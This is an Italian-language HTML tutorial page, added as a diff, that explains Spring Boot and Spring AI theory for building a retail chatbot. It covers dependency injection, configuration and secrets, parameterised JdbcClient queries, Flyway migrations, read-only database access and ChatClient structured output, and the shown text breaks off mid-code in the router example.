@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>G · Spring AI — Teoria</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:ital,wght@0,400;0,600;1,400&family=IBM+Plex+Sans:ital,wght@0,400;0,600;0,700;1,400&display=swap" rel="stylesheet">
+<style>
+:root{--accent:#e6a817;--code-bg:#fffdf0;--prompt-bg:#fffbe6;--warn-bg:#fff8e1;--ok:#2e7d32;--ok-bg:#e8f5e9;
+--label-bg:#f5edd8;--flag:#1565c0;--ic-bg:#f0ede8;--ic:#8b4513;--text:#1d1d1d;--muted:#5b5b5b;--line:#e8e2d4}
+*{box-sizing:border-box}
+html{background:#fff}
+body{background:#fff;color:var(--text);font-family:'IBM Plex Sans',system-ui,sans-serif;font-size:16px;line-height:1.62;margin:0}
+.page{max-width:860px;margin:0 auto;padding:28px 20px 60px}
+a{color:var(--flag)}
+nav.top{display:flex;flex-wrap:wrap;gap:8px 16px;font-size:14px;border-bottom:1px solid var(--line);padding-bottom:10px;margin-bottom:24px}
+nav.top a{text-decoration:none}
+header.cover{border-bottom:3px solid var(--accent);padding-bottom:18px;margin-bottom:26px}
+header.cover .kicker{font-family:'IBM Plex Mono',monospace;font-size:13px;color:var(--muted);letter-spacing:.04em;margin:0}
+header.cover h1{color:var(--accent);font-size:34px;line-height:1.15;margin:6px 0 8px}
+header.cover .sub{font-size:18px;color:#333;margin:0 0 12px}
+.meta{display:flex;flex-wrap:wrap;gap:8px}
+.meta span{background:var(--label-bg);border-radius:4px;padding:2px 9px;font-size:13px}
+h2{color:var(--accent);font-size:25px;line-height:1.25;margin:44px 0 12px;padding-top:6px;border-top:1px solid var(--line)}
+h3{font-size:19px;margin:28px 0 8px}
+h4{font-size:16px;margin:20px 0 6px}
+p,li{overflow-wrap:break-word}
+.toc{background:#fff;border:1px solid var(--line);border-left:3px solid var(--accent);padding:12px 18px;margin:20px 0 28px}
+.toc p{margin:0 0 6px;font-weight:600;color:var(--accent)}
+.toc ol{margin:0;padding-left:22px}
+.toc li{margin:2px 0}
+.toc a{color:var(--text);text-decoration:none}
+.toc a:hover{color:var(--flag)}
+code{font-family:'IBM Plex Mono',monospace;font-size:.88em;background:var(--ic-bg);color:var(--ic);padding:1px 5px;border-radius:3px}
+pre code,.hl code{background:none;color:inherit;padding:0;font-size:inherit}
+.hl{margin:10px 0 18px}
+.hl pre,pre{background:var(--code-bg);border-left:3px solid var(--accent);padding:12px 14px;overflow-x:auto;font-family:'IBM Plex Mono',monospace;font-size:13.5px;line-height:1.5;color:#000;margin:0}
+.code-title{font-family:'IBM Plex Mono',monospace;font-size:12.5px;background:var(--label-bg);display:inline-block;padding:1px 10px;margin:14px 0 0;border-radius:4px 4px 0 0}
+.code-title + .hl{margin-top:0}
+table{border-collapse:collapse;width:100%;margin:12px 0 20px;font-size:14.5px}
+.tbl{overflow-x:auto}
+th,td{border:1px solid var(--line);padding:6px 9px;text-align:left;vertical-align:top}
+thead th{background:var(--accent);color:#fff;font-weight:600}
+tr.excl td{color:#999;text-decoration:line-through}
+.box{border-left:3px solid var(--accent);background:var(--warn-bg);padding:10px 14px;margin:16px 0}
+.box.ok{border-left-color:var(--ok);background:var(--ok-bg)}
+.box.info{border-left-color:var(--flag);background:#eef4fb}
+.box.git{border-left-color:#444;background:#f6f6f4}
+.box-title{font-weight:600;margin:0 0 4px}
+.box > :last-child,.ex > :last-child,.proj > :last-child,.checklist > :last-child{margin-bottom:0}
+.ex{border:1px solid var(--line);border-radius:6px;padding:12px 16px;margin:16px 0}
+.ex-head{font-weight:600;margin:0 0 6px}
+.lvl{display:inline-block;font-size:12px;font-weight:600;padding:1px 8px;border-radius:10px;margin-right:6px;vertical-align:1px}
+.lvl.base{background:var(--ok-bg);color:var(--ok)}
+.lvl.intermedio{background:var(--label-bg);color:#8a6100}
+.lvl.avanzato{background:#fdecea;color:#b3261e}
+details.sol{margin:10px 0 2px;border-top:1px dashed var(--line);padding-top:8px}
+details.sol summary{cursor:pointer;color:var(--flag);font-weight:600;font-size:14.5px}
+details.sol[open] summary{margin-bottom:6px}
+.proj{border:2px solid var(--accent);border-radius:6px;padding:12px 16px;margin:20px 0;background:var(--prompt-bg)}
+.proj-head{font-weight:700;color:#8a6100;margin:0 0 6px}
+.checklist{background:#fff;border:1px dashed var(--accent);padding:10px 16px;margin:18px 0}
+.checklist ul{margin:4px 0;padding-left:20px}
+.flag{color:var(--flag);font-weight:600}
+.mermaid-wrap{border:1px solid var(--line);padding:12px;margin:12px 0 18px;overflow-x:auto;background:#fff}
+.mermaid-wrap pre.mermaid{background:#fff;border:none;font-size:12px;color:#333;margin:0}
+footer{margin-top:50px;border-top:1px solid var(--line);padding-top:12px;font-size:13px;color:var(--muted)}
+/* Pygments: palette standard */
+.hl .k,.hl .kd,.hl .kn,.hl .kp,.hl .kr,.hl .kt,.hl .kc,.hl .nf,.hl .fm,.hl .ow{color:#b8860b;font-weight:700}
+.hl .s,.hl .s1,.hl .s2,.hl .sb,.hl .sc,.hl .se,.hl .sd,.hl .si,.hl .sh,.hl .sx,.hl .sa,.hl .dl{color:#2e7d32}
+.hl .m,.hl .mi,.hl .mf,.hl .mh,.hl .il,.hl .mo,.hl .mb{color:#b85c00}
+.hl .nv,.hl .vi,.hl .vc,.hl .vg{color:#6a1b9a;font-style:italic}
+.hl .c,.hl .c1,.hl .cm,.hl .cs,.hl .ch,.hl .cp,.hl .cpf{color:#6a6a6a;font-style:italic}
+.hl .nd{color:#1565c0}
+.hl .nt{color:#b8860b;font-weight:700}
+.hl .err{border:none;color:#000}
+.hl a,.hl span{text-decoration:none}
+@media (max-width:600px){.page{padding:18px 16px 40px}header.cover h1{font-size:27px}h2{font-size:21px}}
+@media print{
+ @page{size:A4;margin:12mm 0}
+ body{font-size:11pt}
+ .page{max-width:none;padding:0 12mm}
+ nav.top{display:none}
+ a{color:inherit;text-decoration:none}
+ pre,.hl pre{white-space:pre-wrap;word-break:break-word;font-size:9pt}
+ .hl,.ex,.box,.proj,table,.checklist,details.sol,.code-title{break-inside:avoid}
+ h2,h3{break-after:avoid}
+ h2{break-before:auto}
+}
+h3.part{font-size:20px;color:#8a6100;border-bottom:2px solid var(--accent);padding-bottom:4px;margin:38px 0 14px}
+details.sol>summary{cursor:pointer}
+.sintesi-lista li{margin:3px 0}
+.parere{border:2px solid var(--accent);background:#fffdf0;padding:12px 16px;margin:24px 0}
+</style>
+</head>
+<body>
+<div class="page">
+<nav class="top"><a href="index.html">Guide</a> <a href="../index.html">&larr; Presentazione del progetto</a> <a href="07_G_Spring_AI_Teoria.html">Teoria</a> <a href="07_G_Spring_AI_Esercizi.html">Esercizi</a> <a href="S_G_Soluzione_Guida_G.html">Soluzione</a></nav>
+<header class="cover">
+<p class="kicker">Percorso Java + AI · Guida G · Teoria</p>
+<h1>Spring AI: la teoria</h1>
+<p class="sub">Spring Boot, Spring AI, OpenAI, RAG, sicurezza e interfaccia per un chatbot che risponde solo sui dati aziendali</p>
+<div class="meta"><span>Spring Boot 4.1.3</span><span>Spring AI 2.0.3</span><span>Java 21</span><span>solo teoria</span></div>
+</header>
+<div class="toc"><p>Indice</p><ol><li><a href="#sintesi">Sintesi</a></li><li><a href="#g1">G1 · Spring Boot essenziale</a></li><li><a href="#g2">G2 · ChatClient, output strutturato e OpenAI</a></li><li><a href="#g3">G3 · Tool calling con @Tool</a></li><li><a href="#g4">G4 · Memoria della conversazione</a></li><li><a href="#g5">G5 · RAG con pgvector</a></li><li><a href="#g6">G6 · Un assistente con confini: router, quota e controlli</a></li><li><a href="#g7">G7 · Accesso e sicurezza con Spring Security</a></li><li><a href="#g8">G8 · Interfaccia: React, Tabler, Markdown e voce</a></li><li><a href="#g9">G9 · Test, contenitori e rilascio</a></li><li><a href="#riepilogo">Riepilogo</a></li><li><a href="#fonti">Fonti</a></li><li><a href="#parere">Parere finale</a></li></ol></div>
+<h2 id="sintesi">Sintesi</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Questa guida contiene <strong>solo teoria</strong>: che cosa sono Spring Boot e Spring AI, come si collegano a OpenAI, a PostgreSQL con pgvector e a un frontend React, e dove si mettono i confini di sicurezza di un chatbot che risponde solo sui dati aziendali. Gli esercizi e il progetto guida sono nella guida «Esercizi»; il progetto completato, con la procedura e le verifiche, nella guida «Soluzione».</p><p><strong>Che cosa troverai:</strong> nove moduli (G1–G9), ciascuno con una sintesi, spiegazioni passo per passo, codice reale del progetto e tabelle con pro e contro dove ci sono alternative.</p></div>
+<div class="box warn"><p class="box-title">Che cosa è verificato e che cosa no</p><p>Il codice citato è quello del progetto <code>retail-insight-api</code>, compilato e provato (136 test unitari, 30 di integrazione, 44 controlli di fumo). Le chiamate a OpenAI sono state provate solo contro un <strong>server simulato</strong>: nome del modello, base-url, costi e soglia di somiglianza non sono stati verificati con una chiave reale.</p></div>
+<p>Versioni: Spring Boot 4.1.3, Spring AI 2.0.3, Java 21, PostgreSQL 16 con pgvector. La guida originale citava 4.1.1 e 2.0.1; ho aggiornato alle ultime provate. Esistono Boot 4.2.0 e Spring AI 2.1.0, non provate.</p>
+<h3 class="part">Parte 1 · Teoria</h3>
+<h2 id="g1">G1 · Spring Boot essenziale</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Spring Boot crea e collega gli oggetti dell'applicazione al posto tuo (<strong>iniezione delle dipendenze</strong>) e prepara da solo ciò che trova nel classpath (<strong>auto-configurazione</strong>). Tu scrivi classi con le dipendenze nel costruttore, una configurazione in <code>application.yaml</code> e le migrazioni SQL; il resto è già cablato. Il prezzo è la magia: quando qualcosa non parte, bisogna sapere che cosa Boot ha deciso di fare e perché.</p></div>
+<h3 id="g1-t1">1. Inversione del controllo e iniezione delle dipendenze</h3>
+<p>Al giorno 17 hai scritto <code>WeatherClient</code> in modo che ricevesse dall'esterno ciò che gli serviva (il fetcher, l'<code>ObjectMapper</code>) per poterlo testare. Spring generalizza quell'idea: dichiari le classi e, nei <strong>costruttori</strong>, ciò di cui hanno bisogno; il contenitore le crea, le collega e ne gestisce il ciclo di vita. Con un solo costruttore non serve nessuna annotazione di iniezione.</p>
+<p class="code-title">Un servizio con le sue dipendenze (dal progetto)</p>
+<div class="hl"><pre><span></span><span class="nd">@Component</span>
+<span class="kd">public</span><span class="w"> </span><span class="kd">class</span> <span class="nc">QuestionRouter</span><span class="w"> </span><span class="p">{</span>
+
+<span class="w">    </span><span class="kd">private</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">ModelGateway</span><span class="w"> </span><span class="n">gateway</span><span class="p">;</span><span class="w">                       </span><span class="c1">// iniettato da Spring</span>
+<span class="w">    </span><span class="kd">private</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">system</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">Prompts</span><span class="p">.</span><span class="na">load</span><span class="p">(</span><span class="s">"router"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="kd">public</span><span class="w"> </span><span class="nf">QuestionRouter</span><span class="p">(</span><span class="n">ModelGateway</span><span class="w"> </span><span class="n">gateway</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">            </span><span class="c1">// un solo costruttore: nessuna annotazione</span>
+<span class="w">        </span><span class="k">this</span><span class="p">.</span><span class="na">gateway</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">gateway</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</pre></div>
+<p>Conseguenza pratica: ogni classe dichiara che cosa le serve, quindi nei test puoi passare un doppione al posto della dipendenza vera (un <code>ModelGateway</code> finto, un database di prova). È questo che ha permesso di provare tutto il chatbot senza chiamare il modello.</p>
+<h3 id="g1-t2">2. Starter, BOM e auto-configurazione</h3>
+<p>Uno <strong>starter</strong> è una dipendenza Maven che ne porta con sé altre, già compatibili. Il <strong>BOM</strong> (elenco di versioni) del parent di Spring Boot e quello di Spring AI fissano le versioni: nel <code>pom.xml</code> non si scrive la versione dei singoli moduli. L'<strong>auto-configurazione</strong> crea i bean quando trova le classi giuste nel classpath e le proprietà giuste nella configurazione: se vede il driver PostgreSQL e <code>spring.datasource.url</code>, crea il pool di connessioni; se vede lo starter di OpenAI, crea il modello di chat.</p>
+<div class="tbl"><table><thead><tr><th>Starter</th><th>Che cosa fornisce</th><th>Dove si usa nel progetto</th></tr></thead><tbody><tr><td><code>spring-boot-starter-webmvc</code></td><td>Tomcat, Spring MVC, Jackson 3</td><td>controller REST e file statici dell'interfaccia</td></tr><tr><td><code>spring-boot-starter-security</code></td><td>catena di filtri, CSRF, sessione, password</td><td>accesso, ruoli, intestazioni</td></tr><tr><td><code>spring-boot-starter-validation</code></td><td>Bean Validation (<code>@NotBlank</code>, <code>@Min</code>, ...)</td><td>parametri delle API</td></tr><tr><td><code>spring-boot-starter-jdbc</code> + <code>postgresql</code></td><td>pool Hikari, <code>JdbcClient</code>, driver</td><td>tutto l'accesso ai dati</td></tr><tr><td><code>spring-boot-starter-flyway</code></td><td>migrazioni del database all'avvio</td><td>schema, utente di sola lettura</td></tr><tr><td><code>spring-boot-starter-actuator</code></td><td>controlli di stato</td><td><code>/actuator/health</code></td></tr><tr><td><code>spring-ai-starter-model-openai</code></td><td><code>ChatModel</code>, <code>EmbeddingModel</code>, <code>ChatClient.Builder</code></td><td>chat, report, embedding</td></tr><tr><td><code>spring-ai-starter-vector-store-pgvector</code></td><td><code>VectorStore</code> su PostgreSQL</td><td>ricerca nei documenti</td></tr><tr><td><code>spring-ai-starter-model-chat-memory-repository-jdbc</code></td><td>memoria delle conversazioni su database</td><td>voce 19</td></tr></tbody></table></div>
+<div class="box warn"><p class="box-title">Nomi cambiati con Spring Boot 4</p><p>Lo starter web si chiama <code>spring-boot-starter-webmvc</code> (non più <code>spring-boot-starter-web</code>), Flyway ha uno starter proprio (<code>spring-boot-starter-flyway</code>) e Jackson è alla versione 3, con package <code>tools.jackson</code>. Se un tutorial usa i nomi vecchi, non compila: la fonte di verità è la documentazione della versione che usi.</p></div>
+<h3 id="g1-t3">3. Configurazione e segreti</h3>
+<p>La configurazione sta in <code>application.yaml</code>; i valori che cambiano da ambiente a ambiente (indirizzi, password, chiavi) si leggono da <strong>variabili d'ambiente</strong> con la sintassi <code>${NOME:predefinito}</code>. Regola del progetto: <strong>i segreti non hanno valore predefinito</strong>. Se manca <code>DB_PASSWORD</code> l'avvio si ferma con un errore chiaro, invece di partire con una password debole scritta nel repository.</p>
+<p class="code-title">application.yaml (estratto)</p>
+<div class="hl"><pre><span></span>spring:
+  config:
+    import: optional:file:.env[.properties]   # sviluppo locale: legge anche il file .env, se esiste
+  datasource:
+    url: ${DB_URL:jdbc:postgresql://localhost:5432/retail}
+    username: ${DB_USER:retail}
+    password: ${DB_PASSWORD}                  # nessun predefinito: se manca, l'avvio si ferma
+  ai:
+    openai:
+      api-key: ${OPENAI_API_KEY:not-configured}
+      base-url: ${OPENAI_BASE_URL:https://api.openai.com/v1}
+      chat:
+        model: ${OPENAI_CHAT_MODEL:gpt-6-luna}
+</pre></div>
+<p>Il file <code>.env</code> (formato <code>CHIAVE=valore</code>, senza apici) è nel <code>.gitignore</code>; il repository contiene solo <code>.env.example</code> con i nomi delle variabili e nessun valore segreto.</p>
+<h3 id="g1-t4">4. Dati con JdbcClient</h3>
+<p><code>JdbcClient</code> è l'API fluente di Spring per SQL: sparisce il codice ripetitivo di JDBC (connessione, <code>PreparedStatement</code>, ciclo sul <code>ResultSet</code>, chiusura) ma restano i <strong>parametri nominati</strong>, quindi la protezione dalla SQL injection è la stessa della guida D. Le righe si mappano direttamente su un <code>record</code>: le colonne in <code>snake_case</code> finiscono nei componenti in <code>camelCase</code>.</p>
+<p class="code-title">Query con parametri nominati e mappatura su record</p>
+<div class="hl"><pre><span></span><span class="kd">public</span><span class="w"> </span><span class="kd">record</span> <span class="nc">StoreRevenue</span><span class="p">(</span><span class="n">String</span><span class="w"> </span><span class="n">storeId</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">city</span><span class="p">,</span><span class="w"> </span><span class="n">BigDecimal</span><span class="w"> </span><span class="n">revenue</span><span class="p">,</span><span class="w"> </span><span class="n">BigDecimal</span><span class="w"> </span><span class="n">margin</span><span class="p">)</span><span class="w"> </span><span class="p">{}</span>
+
+<span class="n">List</span><span class="o">&lt;</span><span class="n">StoreRevenue</span><span class="o">&gt;</span><span class="w"> </span><span class="n">rows</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">jdbc</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"""</span>
+<span class="s">        SELECT s.store_id, st.city, SUM(s.quantity * s.unit_price) AS revenue, ...</span>
+<span class="s">        FROM sales s JOIN stores st ON st.store_id = s.store_id</span>
+<span class="s">        WHERE s.sale_date BETWEEN :from AND :to</span>
+<span class="s">        GROUP BY s.store_id, st.city ORDER BY revenue DESC"""</span><span class="p">)</span>
+<span class="w">    </span><span class="p">.</span><span class="na">param</span><span class="p">(</span><span class="s">"from"</span><span class="p">,</span><span class="w"> </span><span class="n">from</span><span class="p">)</span>
+<span class="w">    </span><span class="p">.</span><span class="na">param</span><span class="p">(</span><span class="s">"to"</span><span class="p">,</span><span class="w"> </span><span class="kd">to</span><span class="p">)</span><span class="w">                       </span><span class="c1">// mai concatenare i valori nella stringa SQL</span>
+<span class="w">    </span><span class="p">.</span><span class="na">query</span><span class="p">(</span><span class="n">StoreRevenue</span><span class="p">.</span><span class="na">class</span><span class="p">)</span>
+<span class="w">    </span><span class="p">.</span><span class="na">list</span><span class="p">();</span>
+</pre></div>
+<h3 id="g1-t5">5. Endpoint REST, validazione ed errori</h3>
+<p>Un <code>@RestController</code> espone metodi HTTP; Spring converte i record in JSON. La <strong>validazione</strong> si dichiara con annotazioni sui parametri (<code>@Min</code>, <code>@Max</code>, <code>@Pattern</code>, <code>@NotBlank</code>) e i fallimenti diventano risposte 400. Gli errori si raccolgono in un <code>@RestControllerAdvice</code> e escono nel formato standard <strong>Problem Details</strong> (RFC 9457): <code>title</code>, <code>status</code>, <code>detail</code>, <code>instance</code>. Il <code>detail</code> è scritto per l'utente; l'errore tecnico completo va solo nel log del server.</p>
+<p class="code-title">Risposta reale a un periodo non valido (dal progetto)</p>
+<div class="hl"><pre><span></span>HTTP 400
+{
+  "detail": "la data finale 2026-11-01 precede quella iniziale 2026-11-30",
+  "instance": "/api/reports/by-store",
+  "status": 400,
+  "title": "Bad Request"
+}
+</pre></div>
+<div class="box "><p class="box-title">Due formati di errore, e perché</p><p>Gli errori generati dai <em>controller</em> sono Problem Details. Quelli generati dai <em>filtri</em> di Spring Security (login fallito, 401 senza sessione, 403 per CSRF mancante) hanno un corpo più semplice, <code>{"error": "..."}</code>, perché i filtri agiscono prima che Spring MVC entri in gioco. Un client robusto guarda lo <em>stato HTTP</em>, non la forma del corpo.</p></div>
+<h3 id="g1-t6">6. Flyway: lo schema come codice</h3>
+<p><strong>Flyway</strong> applica all'avvio le migrazioni <code>V1__...sql</code>, <code>V2__...sql</code>, ... in ordine e ricorda quali ha già eseguito. Regola: <strong>una migrazione applicata non si modifica mai</strong>; ogni cambiamento è una nuova migrazione. Così il database di un collega, quello di test e quello di produzione arrivano allo stesso schema partendo da stati diversi.</p>
+<div class="tbl"><table><thead><tr><th>Migrazione</th><th>Contenuto</th></tr></thead><tbody><tr><td><code>V1__schema.sql</code></td><td>estensione <code>vector</code>, tabelle di dominio, vista <code>v_sales_enriched</code></td></tr><tr><td><code>V2__reference_data.sql</code></td><td>negozi, categorie, prodotti</td></tr><tr><td><code>V3__app_tables.sql</code></td><td>utenti, quote, conversazioni, memoria</td></tr><tr><td><code>V4__doc_chunks.sql</code></td><td>frammenti dei documenti con <code>vector(1536)</code> e indice HNSW</td></tr><tr><td><code>V5__agent_readonly.sql</code></td><td>ruolo <code>agent_ro</code> e permessi di sola lettura</td></tr></tbody></table></div>
+<p>Flyway sostituisce nei file SQL i <strong>segnaposto</strong> <code>${nome}</code> con valori di configurazione: la password dell'utente a sola lettura entra nella migrazione <code>V5</code> da <code>AGENT_DB_PASSWORD</code> senza essere scritta nel repository. Il prezzo: la password non può contenere apici né il simbolo <code>$</code>.</p>
+<h3 id="g1-t7">7. Più DataSource: quando Boot si fa da parte</h3>
+<p>L'auto-configurazione agisce solo se non hai già definito tu il bean (<code>@ConditionalOnMissingBean</code>). Il progetto ha <strong>due</strong> connessioni con permessi diversi: appena ne dichiari una, Boot non ne crea più nessuna, e anche il <code>JdbcClient</code> va dichiarato a mano. <code>@Primary</code> indica quale usare quando non specifichi altro; <code>@Qualifier</code> sceglie quella a sola lettura.</p>
+<p class="code-title">DataSourceConfig.java · i due JdbcClient</p>
+<div class="hl"><pre><span></span><span class="nd">@Bean</span>
+<span class="nd">@Primary</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">JdbcClient</span><span class="w"> </span><span class="nf">ownerJdbc</span><span class="p">(</span><span class="n">DataSource</span><span class="w"> </span><span class="n">dataSource</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">JdbcClient</span><span class="p">.</span><span class="na">create</span><span class="p">(</span><span class="n">dataSource</span><span class="p">);</span>
+<span class="p">}</span>
+</pre></div>
+<p class="code-title">DataSourceConfig.java</p>
+<div class="hl"><pre><span></span><span class="nd">@Bean</span>
+<span class="nd">@Qualifier</span><span class="p">(</span><span class="n">READ_ONLY</span><span class="p">)</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">JdbcClient</span><span class="w"> </span><span class="nf">readOnlyJdbc</span><span class="p">(</span><span class="nd">@Qualifier</span><span class="p">(</span><span class="s">"readOnlyDataSource"</span><span class="p">)</span><span class="w"> </span><span class="n">DataSource</span><span class="w"> </span><span class="n">ds</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">JdbcClient</span><span class="p">.</span><span class="na">create</span><span class="p">(</span><span class="n">ds</span><span class="p">);</span>
+<span class="p">}</span>
+</pre></div>
+<p>Un errore che si incontra davvero: un solo <code>JdbcClient</code> esistente e a sola lettura fa fallire la creazione degli utenti con «permission denied for table app_user». È il difetto che questa struttura impedisce per costruzione: il chatbot <strong>non può</strong> ricevere per sbaglio la connessione che scrive.</p>
+<h2 id="g2">G2 · ChatClient, output strutturato e OpenAI</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Il <code>ChatClient</code> è l'API di Spring AI per parlare con un modello: costruisci il prompt, scegli strumenti e consigli (advisor), chiami e ottieni testo oppure un oggetto Java già convertito (<code>.entity(...)</code>). Il fornitore (OpenAI) si configura con tre proprietà: chiave, indirizzo, modello. Tutto il resto del codice non sa quale fornitore c'è sotto.</p></div>
+<h3 id="g2-t1">1. ChatModel, ChatClient e ChatClient.Builder</h3>
+<div class="tbl"><table><thead><tr><th>Oggetto</th><th>Ruolo</th><th>Quando lo usi</th></tr></thead><tbody><tr><td><code>ChatModel</code></td><td>interfaccia bassa: una richiesta, una risposta</td><td>nei test (un finto restituisce un testo fisso); raramente nel codice applicativo</td></tr><tr><td><code>ChatClient.Builder</code></td><td>bean pronto, già collegato al modello configurato</td><td>lo inietti e lo trasformi in un <code>ChatClient</code></td></tr><tr><td><code>ChatClient</code></td><td>API fluente: <code>prompt()</code>, <code>system()</code>, <code>user()</code>, <code>tools()</code>, <code>advisors()</code>, <code>call()</code></td><td>tutto il codice applicativo</td></tr></tbody></table></div>
+<p>Il progetto non sparge <code>ChatClient</code> ovunque: lo racchiude in <strong>un solo punto</strong>, <code>ModelGateway</code>. Lì si controlla la chiave prima di chiamare e ogni errore del provider diventa una <code>AiUnavailableException</code> con un messaggio per l'utente che <strong>non contiene mai</strong> dettagli della richiesta (né chiavi né testi).</p>
+<p class="code-title">ModelGateway.java · text</p>
+<div class="hl"><pre><span></span><span class="kd">public</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="nf">text</span><span class="p">(</span><span class="n">List</span><span class="o">&lt;</span><span class="n">Message</span><span class="o">&gt;</span><span class="w"> </span><span class="n">messages</span><span class="p">,</span><span class="w"> </span><span class="n">Object</span><span class="p">...</span><span class="w"> </span><span class="n">tools</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">guard</span><span class="p">.</span><span class="na">require</span><span class="p">();</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">run</span><span class="p">(()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">ChatClient</span><span class="p">.</span><span class="na">ChatClientRequestSpec</span><span class="w"> </span><span class="n">spec</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">client</span><span class="p">.</span><span class="na">prompt</span><span class="p">().</span><span class="na">messages</span><span class="p">(</span><span class="n">messages</span><span class="p">);</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">tools</span><span class="p">.</span><span class="na">length</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">spec</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">spec</span><span class="p">.</span><span class="na">tools</span><span class="p">(</span><span class="n">tools</span><span class="p">);</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="n">spec</span><span class="p">.</span><span class="na">call</span><span class="p">().</span><span class="na">content</span><span class="p">();</span>
+<span class="w">    </span><span class="p">});</span>
+<span class="p">}</span>
+</pre></div>
+<h3 id="g2-t2">2. Output strutturato</h3>
+<p><code>.entity(KpiComment.class)</code> fa in una riga ciò che nella guida E richiedeva istruzioni sul formato, parsing con Jackson e gestione dei blocchi Markdown: Spring AI aggiunge al prompt lo schema JSON del record e converte la risposta. Nel progetto lo usa il <strong>router</strong> (<code>RouteDecision(Route route)</code>) e il commento ai KPI. Due avvertenze:</p>
+<ul><li>la <strong>validazione dei valori</strong> resta tua: lo schema dice che <code>tendenza</code> è una stringa, non che debba essere «crescita», «stabile» o «calo» (per questo il router usa un <code>enum</code>);</li><li>una risposta può comunque non rispettare lo schema: <code>ModelGateway.structured</code> la trasforma in un errore chiaro invece di lasciar passare un <code>null</code>.</li></ul>
+<p class="code-title">QuestionRouter.java · output strutturato</p>
+<div class="hl"><pre><span></span><span class="kd">public</span><span class="w"> </span><span class="n">Route</span><span class="w"> </span><span class="nf">route</span><span class="p">(</span><span class="n">String</span><span class="w"> </span><span class="n">question</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">previousQuestion</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">StringBuilder</span><span class="w"> </span><span class="n">user</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">();</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">previousQuestion</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="kc">null</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="n">previousQuestion</span><span class="p">.</span><span class="na">isBlank</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">user</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;domanda_precedente&gt;"</span><span class="p">).</span><span class="na">append</span><span class="p">(</span><span class="n">neutralize</span><span class="p">(</span><span class="n">previousQuestion</span><span class="p">)).</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;/domanda_precedente&gt;\n"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="n">user</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;domanda&gt;"</span><span class="p">).</span><span class="na">append</span><span class="p">(</span><span class="n">neutralize</span><span class="p">(</span><span class="n">question</span><span class="p">)).</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;/domanda&gt;"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">List</span><span class="o">&lt;</span><span class="n">Message</span><span class="o">&gt;</span><span class="w"> </span><span class="n">messages</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">List</span><span class="p">.</span><span class="na">of</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">SystemMessage</span><span class="p">(</span><span class="n">system</span><span class="p">),</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">UserMessage</span><span class="p">(</span><span class="n">user</span><span class="p">.</span><span class="na">toString</span><span class="p">()));</span>
+<span class="w">    </span><span class="n">RouteDecision</span><span class="w"> </span><span class="n">decision</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">gateway</span><span class="p">.</span><span class="na">structured</span><span class="p">(</span><span class="n">messages</span><span class="p">,</span><span class="w"> </span><span class="n">RouteDecision</span><span class="p">.</span><span class="na">class</span><span class="p">);</span>
